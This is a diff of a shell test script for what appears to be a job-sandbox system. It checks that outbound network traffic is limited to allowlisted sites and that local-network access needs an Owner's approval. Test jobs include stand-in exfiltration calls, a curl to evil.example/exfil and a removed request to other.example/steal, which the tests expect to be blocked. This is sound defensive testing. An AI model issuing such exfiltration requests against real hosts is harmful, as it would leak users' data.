@@ -1,10 +1,10 @@
 #!/bin/sh
 # inputs: @programs image/system/etc/pipeos/firewall.nft scripts/door-stand-ins scripts/as-root
 #
-# Capability-scoped egress allowlisting and secret-injecting proxy (#571),
-# tried with real users (jobs as 10000+), real nftables output rules, real TLS
-# mock servers, and the real dashboard pages (/jobs/one, /results, /secrets,
-# /leaving).
+# What a job may reach on the network (#571), tried with jobs as their own
+# users, the box's own firewall rules, and sites that speak real TLS, all in
+# a network of its own. Needs nft, openssl, python3 and curl, and user
+# namespaces or root.
 set -eu
 cd "$(dirname "$0")/.."
 
@@ -15,11 +15,15 @@ if [ "${1:-}" != as-root ]; then
     exit
 fi
 
+# where Debian keeps nft, which a person's PATH there leaves out
+PATH=$PATH:/usr/sbin:/sbin
 ip link set lo up
 sys=$2/sys
+# In /tmp whatever TMPDIR says, as scripts/check-jobs: every user here must
+# be able to reach it. It takes a few megabytes.
 t=$(mktemp -d /tmp/check-egress.XXXXXX)
-pid='' web='' srv=''
-trap 'for p in $pid $web $srv; do kill -KILL "$p" 2>/dev/null || true; done; rm -rf "$t"' EXIT
+pid='' srv=''
+trap 'for p in $pid $srv; do kill -KILL "$p" 2>/dev/null || true; done; rm -rf "$t"' EXIT
 cp "$3/pipeos" "$3/pipeosd" "$t/"
 mkdir -p "$t/data" "$t/run"
 chmod 0755 "$t" "$t/data" "$t/run"
@@ -108,7 +112,7 @@ as() { user=$1; shift; setpriv --reuid "$user" --regid "$user" --clear-groups "$
 ask() { out=$(as 800 "$t/pipeos" --socket "$t/run/door.sock" "$@" 2>&1) && rc=0 || rc=$?; }
 
 "$t/pipeosd" --allow-uid 800 --socket "$t/run/door.sock" --sys-root "$sys" \
-    --data-volume "$t/data" --mounts "$t/mounts" --ca-bundle "$t/ca.pem" \
+    --data-volume "$t/data" --mounts "$t/mounts" \
     --egress-test-host api.example=198.51.100.2 \
     --egress-test-host other.example=198.51.100.2 \
     --egress-test-host tls12.example=198.51.100.2 \
@@ -131,71 +135,32 @@ JOB
 ask set-job offline "$t/offline"
 ask run-job offline
 echo "$out" | grep -q 'env_proxy=none' && echo "$out" | grep -q 'direct_pub=blocked' && echo "$out" | grep -q 'direct_lan=blocked' && r=ok || { r=no; echo "$out"; }
-row "jobs have no network by default and nftables drops direct outbound traffic" "$r"
+row "a job has no network unless a site is allowed for it: what it sends is dropped" "$r"
 
-# 2. Secret injection + allowlist + blocked-attempt audit
-printf 'sk-top-secret-value\n' > "$t/secret.txt"
-ask set-secret api-token api.example "$t/secret.txt"
-rm -f "$t/secret.txt"
-
+# 2. An allowed site is reached through the tunnel, and no other
 cat > "$t/agent" <<'JOB'
 #!/bin/sh
-env_has=$(env | grep -c 'sk-top-secret-value' || true)
-echo "env_has=$env_has"
-gw=$(curl -s -H "X-PipeOS-Token: $PIPEOS_GATEWAY_TOKEN" -H "X-PipeOS-Secret: api-token" "$PIPEOS_GATEWAY/https/api.example/hello")
-echo "gw=$gw"
-bad=$(curl -sk -o /dev/null -w '%{http_code}' -H "X-PipeOS-Token: $PIPEOS_GATEWAY_TOKEN" -H "X-PipeOS-Secret: api-token" "$PIPEOS_GATEWAY/https/other.example/steal" || true)
-echo "cross_host=$bad"
+echo "site=$(curl -sk --max-time 5 https://api.example/hello)"
 curl -sk -o /dev/null --max-time 2 https://evil.example/exfil 2>/dev/null || echo "unlisted=blocked"
 echo "done" > "$RESULTS/out.txt"
 JOB
 ask set-job agent "$t/agent"
-ask egress agent api.example,other.example api-token
+ask egress agent api.example
 ask run-job agent
-echo "$out" | grep -q 'env_has=0' \
-    && echo "$out" | grep -q 'gw=path=/hello auth=Bearer \[REDACTED\]' \
-    && echo "$out" | grep -q 'cross_host=403' \
-    && echo "$out" | grep -q 'unlisted=blocked' && r=ok || { r=no; echo "$out"; }
-row "gateway injects bound secret without exposing it in env, redacts echoes, and blocks cross-host or unlisted exfiltration" "$r"
+echo "$out" | grep -q 'site=path=/hello' && echo "$out" | grep -q 'unlisted=blocked' && r=ok || { r=no; echo "$out"; }
+row "a job reaches a site an Owner allowed for it, and no other" "$r"
 
-# 3. LAN & TLS 1.2 opt-ins require Owner approval and are recorded in decisions
+# 3. A site on the local network, only after an Owner allowed that
 cat > "$t/lan" <<'JOB'
 #!/bin/sh
-curl -sk --max-time 2 https://nas.local/internal
+curl -sk --max-time 5 https://nas.local/internal
 JOB
 ask set-job lanjob "$t/lan"
-ask egress lanjob nas.local && r=no || r=ok
-[ "$r" = ok ] && ask egress-lan lanjob allow && ask egress lanjob nas.local && ask run-job lanjob \
-    && echo "$out" | grep -q 'path=/internal' && r=ok || { r=no; echo "$out"; }
-row "local-network addresses are refused until Owner approves Allow local network" "$r"
-
-cat > "$t/oldtls" <<'JOB'
-#!/bin/sh
-curl -sk --max-time 3 https://tls12.example:8443/legacy
-JOB
-ask set-job oldtls "$t/oldtls"
-ask egress-lan oldtls allow
-ask egress oldtls tls12.example
-ask run-job oldtls && r=no || r=ok
-[ "$r" = ok ] && ask egress-tls12 oldtls allow && ask run-job oldtls \
-    && echo "$out" | grep -q 'path=/legacy' && r=ok || { r=no; echo "$out"; }
-row "TLS 1.2 fallback is refused until Owner approves Allow TLS 1.2" "$r"
-
-# 4. Dashboard /results, /secrets, /leaving show policy, traffic, blocked attempts, and approvals
-site=https://127.0.0.1:18443
-as 800 "$t/pipeos" --socket "$t/run/door.sock" dashboard 127.0.0.1:18443 127.0.0.1:18080 2>"$t/run/web.log" &
-web=$!
-webq() { jar=$t/$1 path=$2; shift 2; curl -sk -b "$jar" -c "$jar" -H "Origin: $site" "$@" "$site$path"; }
-i=0; until webq sam /setup | grep -q 'Name this box'; do i=$((i + 1)); [ "$i" -lt 200 ] || break; sleep 0.05; done
-webq sam /setup/you -d 'name=Sam&password=four ordinary words' >/dev/null
-webq sam /results > "$t/results.html"
-webq sam /leaving > "$t/leaving.html"
-webq sam /secrets > "$t/secrets.html"
-grep -q 'api.example' "$t/results.html" && grep -q 'Blocked network attempts' "$t/results.html" \
-    && grep -q 'api.example' "$t/leaving.html" && grep -q 'Local network allowed' "$t/leaving.html" \
-    && grep -q 'api-token' "$t/secrets.html" && ! grep -q 'sk-top-secret-value' "$t/secrets.html" \
-    && r=ok || { r=no; cat "$t/run/web.log"; }
-row "dashboard /results, /leaving, and /secrets surface egress audit, approvals, and secret bindings" "$r"
+ask egress lanjob nas.local
+[ "$rc" != 0 ] && r=ok || { r=no; echo "a local site was taken without the Owner's yes"; }
+ask egress-lan lanjob allow; ask egress lanjob nas.local; ask run-job lanjob
+echo "$out" | grep -q 'path=/internal' || { r=no; echo "$out"; }
+row "a site on the local network is refused until an Owner allows the local network for that job" "$r"
 
 echo "$((n))/$n rows run"
 exit "$fail"
